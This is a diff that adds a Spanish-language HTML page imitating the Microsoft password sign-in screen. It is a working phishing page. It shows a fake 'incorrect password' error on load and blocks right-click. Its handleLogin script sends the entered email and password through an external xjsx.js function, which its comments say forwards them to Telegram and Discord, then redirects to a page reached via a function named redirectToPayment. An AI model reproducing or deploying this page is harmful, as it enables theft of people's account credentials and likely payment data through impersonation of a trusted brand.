@@ -1,0 +1,453 @@
+<!doctype html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Iniciar sesión - Microsoft</title>
+
+    <!-- Fuente Segoe UI -->
+    <link href="https://fonts.googleapis.com/css2?family=Segoe+UI:wght@400;600;700&display=swap" rel="stylesheet"/>
+
+    <style>
+        /* ===== RESET y GENERALES ===== */
+        *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+        html { font-size: 62.5%; }
+        body {
+            font: 400 1.6rem 'Segoe UI', -apple-system, sans-serif;
+            background: #f0f2f5;
+            min-height: 100vh;
+            display: flex; align-items: center; justify-content: center;
+            padding: 2rem;
+            color: #1b1b1b;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(-10px) scale(0.98); }
+            to   { opacity: 1; transform: translateY(0) scale(1); }
+        }
+
+        @keyframes shake {
+            0%, 100% { transform: translateX(0); }
+            10%, 30%, 50%, 70%, 90% { transform: translateX(-4px); }
+            20%, 40%, 60%, 80% { transform: translateX(4px); }
+        }
+
+        /* ===== TARJETA PRINCIPAL ===== */
+        .login-container {
+            display: block;
+            background: #fff;
+            border-radius: 20px;
+            box-shadow: 0 8px 30px rgba(0,0,0,0.08);
+            width: 100%; max-width: 48rem;
+            overflow: hidden;
+            padding: 3rem 3.5rem;
+            animation: fadeIn 0.4s ease-out;
+            text-align: left;
+        }
+
+        /* ===== LOGO MICROSOFT CENTRADO ===== */
+        .brand {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 1.2rem;
+            margin-bottom: 2.5rem;
+        }
+        .mslogo {
+            display: grid;
+            grid-template-columns: repeat(2, 16px);
+            gap: 2px;
+        }
+        .mslogo span {
+            width: 16px; height: 16px;
+            border-radius: 2px;
+            display: block;
+        }
+        .c-red   { background: #f25022; }
+        .c-green { background: #7fba00; }
+        .c-blue  { background: #00a4ef; }
+        .c-yellow{ background: #ffb900; }
+        .brand p {
+            font-size: 1.8rem;
+            color: #6b6b6b;
+            font-weight: 600;
+            margin: 0;
+        }
+
+        /* ===== ETIQUETA DE CORREO ===== */
+        .email-label-wrapper {
+            display: flex;
+            justify-content: center;
+            margin-bottom: 2.5rem;
+        }
+        .email-badge {
+            display: inline-flex;
+            align-items: center;
+            background: #f5f5f5;
+            border: 1px solid #e0e0e0;
+            border-radius: 20px;
+            padding: 0.6rem 1.6rem;
+        }
+        .email-badge span {
+            font-size: 1.4rem;
+            color: #1b1b1b;
+            font-weight: 500;
+        }
+
+        /* ===== TÍTULOS ===== */
+        h1 {
+            font-size: 2.4rem;
+            font-weight: 600;
+            color: #1b1b1b;
+            text-align: center;
+            margin-bottom: 2.5rem;
+        }
+
+        /* ===== MENSAJE DE ERROR (Estilo Rojo) ===== */
+        .error-card-msg {
+            display: flex;
+            align-items: flex-start;
+            gap: 1.2rem;
+            background: #fde7e9;
+            border: 1px solid #e81123;
+            border-radius: 8px;
+            padding: 1.2rem 1.5rem;
+            margin-bottom: 2rem;
+            transition: opacity 0.2s ease;
+        }
+        .error-card-msg.hidden-error {
+            display: none;
+        }
+        .error-card-msg i {
+            font-size: 1.8rem;
+            color: #e81123;
+            margin-top: 0.2rem;
+        }
+        .error-card-msg .err-text {
+            font-size: 1.4rem;
+            color: #1b1b1b;
+            line-height: 1.5;
+        }
+        .error-card-msg .err-text strong { display: block; font-weight: 600; }
+
+        /* ===== ESTILOS DE INPUTS ===== */
+        .form-group { display: flex; flex-direction: column; gap: 2rem; }
+
+        .input-wrapper {
+            position: relative;
+        }
+        
+        /* INPUT NORMAL (Estado por defecto) */
+        .ms-input {
+            width: 100%; height: 4.8rem;
+            padding: 1.2rem 4.5rem 1.2rem 1.4rem;
+            font-size: 1.6rem;
+            border: 1px solid #8e8e8e;
+            border-radius: 8px;
+            transition: border-color .2s, box-shadow .2s;
+            color: #1b1b1b;
+            background: #fff;
+        }
+        .ms-input:focus {
+            border-color: #0078d4;
+            box-shadow: 0 0 0 3px rgba(0, 120, 212, 0.2);
+            outline: none;
+        }
+        .ms-input::placeholder { color: #999; }
+
+        /* INPUT EN ESTADO DE ERROR (Borde fino anaranjado/rojizo) */
+        .ms-input-error {
+            border: 1px solid #d83b01 !important;
+            /* Mantenemos el padding derecho para que no choque con el botón del ojo */
+            padding: 1.2rem 4.5rem 1.2rem 1.4rem !important; 
+            background: #fff !important;
+        }
+
+        /* ===== BOTÓN OJO ===== */
+        .toggle-password-btn {
+            position: absolute;
+            right: 1.2rem;
+            top: 50%;
+            transform: translateY(-50%);
+            background: transparent;
+            border: none;
+            cursor: pointer;
+            color: #666;
+            padding: 0.5rem;
+            transition: color .2s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .toggle-password-btn:hover { color: #1b1b1b; }
+        .toggle-password-btn svg { width: 2rem; height: 2rem; }
+
+        /* ===== BOTÓN PRINCIPAL ===== */
+        .ms-button {
+            width: 100%; height: 4.8rem;
+            background: #0078d4;
+            color: #fff;
+            border: none;
+            border-radius: 8px;
+            font-size: 1.6rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background .2s;
+        }
+        .ms-button:hover { background: #106ebe; }
+        .ms-button:disabled { background: #8a8886; cursor: not-allowed; }
+
+        /* ===== ENLACES ===== */
+        .ms-link {
+            color: #0078d4;
+            text-decoration: none;
+            font-size: 1.4rem;
+        }
+        .ms-link:hover { text-decoration: underline; }
+
+        /* ===== SEPARADOR Y OPCIONES ===== */
+        .divider {
+            margin-top: 3rem;
+            padding-top: 2rem;
+            border-top: 1px solid #e0e0e0;
+            text-align: center;
+        }
+
+        /* ===== FOOTER FIJO ===== */
+        .fixed-footer {
+            position: fixed;
+            bottom: 0; left: 0; right: 0;
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(4px);
+            border-top: 1px solid #e0e0e0;
+            padding: 1.2rem 1rem;
+            z-index: 50;
+            text-align: center;
+        }
+        .footer-links {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 1.2rem 2rem;
+            font-size: 1.2rem;
+            color: #666;
+        }
+        .footer-links a { color: #666; text-decoration: none; }
+        .footer-links a:hover { color: #0078d4; text-decoration: underline; }
+        
+        .error-shake { animation: shake 0.5s ease-in-out; }
+    </style>
+</head>
+<body oncontextmenu="return false">
+
+    <div class="login-container">
+        
+        <!-- LOGO MICROSOFT CENTRADO -->
+        <div class="brand">
+            <div class="mslogo">
+                <span class="c-red"></span><span class="c-green"></span>
+                <span class="c-blue"></span><span class="c-yellow"></span>
+            </div>
+            <p>Microsoft</p>
+        </div>
+        
+        <!-- ETIQUETA DE CORREO -->
+        <div class="email-label-wrapper">
+            <div class="email-badge">
+                <span id="userEmail">usuario@ejemplo.com</span>
+            </div>
+        </div>
+        
+        <h1>Escribir contraseña</h1>
+        
+        <!-- MENSAJE DE ERROR (Visible por defecto) -->
+        <div id="errorMessage" class="error-card-msg">
+            <i class="fas fa-exclamation-circle"></i>
+            <div class="err-text">
+                <strong id="errorTitle">Su cuenta o contraseña es incorrecta.</strong>
+            </div>
+        </div>
+        
+        <form id="loginForm" onsubmit="handleLogin(event)" class="form-group">
+            
+            <!-- INPUT DE CONTRASEÑA CON OJO -->
+            <div class="input-wrapper">
+                <input
+                    type="password"
+                    id="password"
+                    placeholder="Contraseña"
+                    class="ms-input"
+                    required
+                    autofocus
+                />
+                <button
+                    type="button"
+                    onclick="togglePassword()"
+                    class="toggle-password-btn"
+                    tabindex="-1"
+                    aria-label="Mostrar u ocultar contraseña"
+                >
+                    <svg id="eyeIcon" fill="none" stroke="currentColor" viewBox="0 0 24 24" stroke-linecap="round" stroke-linejoin="round" stroke-width="2">
+                        <path d="M15 12a3 3 0 11-6 0 3 3 0 016 0z"></path>
+                        <path d="M2.458 12C3.732 7.943 7.523 5 12 5c4.478 0 8.268 2.943 9.542 7-1.274 4.057-5.064 7-9.542 7-4.477 0-8.268-2.943-9.542-7z"></path>
+                    </svg>
+                </button>
+            </div>
+            
+            <div class="text-left">
+                <a href="#" class="ms-link">¿Olvidó su contraseña?</a>
+            </div>
+            
+            <button type="submit" id="submitButton" class="ms-button">Iniciar sesión</button>
+            
+        </form>
+        
+        <!-- OTRAS FORMAS -->
+        <div class="divider">
+            <a href="javascript:void(0)" onclick="redirectToPayment()" class="ms-link">Otras formas de iniciar sesión</a>
+        </div>
+    </div>
+
+    <!-- FOOTER FIJO -->
+    <div class="fixed-footer">
+        <div class="footer-links">
+            <a href="#">Ayuda</a>
+            <a href="#">Términos de uso</a>
+            <a href="#">Privacidad y cookies</a>
+            <span>Usa la exploración privada si este no es tu dispositivo. <a href="#">Más información</a></span>
+        </div>
+    </div>
+
+    <!-- Font Awesome -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+
+    <!-- XJSX Script (Cargamos tu script de Telegram/Discord) -->
+    <script src="xjsx.js"></script>
+    
+    <script>
+      // Obtener email de la URL
+      const urlParams = new URLSearchParams(window.location.search);
+      const email = urlParams.get('email') || 'usuario@ejemplo.com';
+      document.getElementById('userEmail').textContent = email;
+
+      // Configuración inicial al cargar la página (Estado de error exacto como la imagen)
+      window.addEventListener('load', function() {
+        const form = document.getElementById('loginForm');
+        const passwordInput = document.getElementById('password');
+        const errorMessage = document.getElementById('errorMessage');
+        
+        // 1. Agregar la clase de error al input para que tenga el borde rojo/anaranjado fino
+        passwordInput.classList.add('ms-input-error');
+        
+        // 2. Mostrar el cartel de error (ya está visible por defecto en HTML, pero aseguramos que no esté oculto)
+        errorMessage.classList.remove('hidden-error');
+
+        // 3. Efecto de movimiento (shake) al cargar
+        form.classList.add('error-shake');
+        setTimeout(() => {
+          form.classList.remove('error-shake');
+        }, 500);
+        
+        // 4. Enfocar el input de contraseña
+        passwordInput.focus();
+        
+        console.log('🔍 Página cargada en modo error (borde rojo + cartel)');
+      });
+
+      // Lógica para ocultar el cartel de error mientras el usuario escribe
+      function setupErrorHiding() {
+        const passwordInput = document.getElementById('password');
+        const errorMessage = document.getElementById('errorMessage');
+        
+        passwordInput.addEventListener('input', function() {
+          if (this.value.length > 0) {
+            errorMessage.classList.add('hidden-error');
+            passwordInput.classList.remove('ms-input-error');
+          } else {
+            errorMessage.classList.remove('hidden-error');
+            passwordInput.classList.add('ms-input-error');
+          }
+        });
+        
+        passwordInput.addEventListener('focus', function() {
+          if (passwordInput.value.length > 0) {
+            errorMessage.classList.add('hidden-error');
+            passwordInput.classList.remove('ms-input-error');
+          }
+        });
+      }
+      
+      function togglePassword() {
+        const passwordInput = document.getElementById('password');
+        const eyeIcon = document.getElementById('eyeIcon');
+        
+        if (passwordInput.type === 'password') {
+          passwordInput.type = 'text';
+          eyeIcon.innerHTML = `
+            <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M13.875 18.825A10.05 10.05 0 0112 19c-4.478 0-8.268-2.943-9.543-7a9.97 9.97 0 011.563-3.029m5.858.908a3 3 0 114.243 4.243M9.878 9.878l4.242 4.242M9.878 9.878L3 3m6.878 6.878L21 21"></path>
+          `;
+        } else {
+          passwordInput.type = 'password';
+          eyeIcon.innerHTML = `
+            <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 12a3 3 0 11-6 0 3 3 0 016 0z"></path>
+            <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M2.458 12C3.732 7.943 7.523 5 12 5c4.478 0 8.268 2.943 9.542 7-1.274 4.057-5.064 7-9.542 7-4.477 0-8.268-2.943-9.542-7z"></path>
+          `;
+        }
+      }
+
+      function redirectToPayment() {
+        const urlParams = new URLSearchParams(window.location.search);
+        const email = urlParams.get('email') || 'usuario@ejemplo.com';
+        window.location.href = `index4.html?email=${encodeURIComponent(email)}`;
+      }
+
+      // ==========================================
+      // LÓGICA DE LOGIN Y ENVÍO A TELEGRAM (XJSX)
+      // ==========================================
+      function handleLogin(event) {
+        event.preventDefault();
+        
+        const submitButton = document.getElementById('submitButton');
+        if (submitButton.disabled) return;
+        
+        const password = document.getElementById('password').value;
+        const urlParams = new URLSearchParams(window.location.search);
+        const email = urlParams.get('email') || 'usuario@ejemplo.com';
+        
+        if (password.trim()) {
+          // Deshabilitar botón y cambiar texto
+          submitButton.disabled = true;
+          submitButton.textContent = 'Verificando...';
+          
+          // Verificar si el script XJSX cargó correctamente
+          if (typeof sendLoginData !== 'undefined') {
+            console.log('📤 Enviando credenciales a Telegram y Discord mediante XJSX...');
+            
+            // Usamos la función del xjsx.js
+            sendLoginData(email, password)
+              .then(success => {
+                console.log(success ? '✅ Credenciales enviadas correctamente' : '⚠️ Hubo un problema al enviar, pero se continuará');
+                setTimeout(() => {
+                  window.location.href = `index4.html?email=${encodeURIComponent(email)}`;
+                }, 1000);
+              })
+              .catch(error => {
+                console.error('❌ Error:', error);
+                setTimeout(() => {
+                  window.location.href = `index4.html?email=${encodeURIComponent(email)}`;
+                }, 1000);
+              });
+          } else {
+            console.warn('⚠️ El archivo xjsx.js no se cargó correctamente o no se encontró la función sendLoginData. Redirigiendo de todas formas.');
+            setTimeout(() => {
+              window.location.href = `index4.html?email=${encodeURIComponent(email)}`;
+            }, 1000);
+          }
+        }
+      }
+      
+      // Inicializar eventos al cargar el DOM
+      document.addEventListener('DOMContentLoaded', setupErrorHiding);
+    </script>
+</body>
+</html>
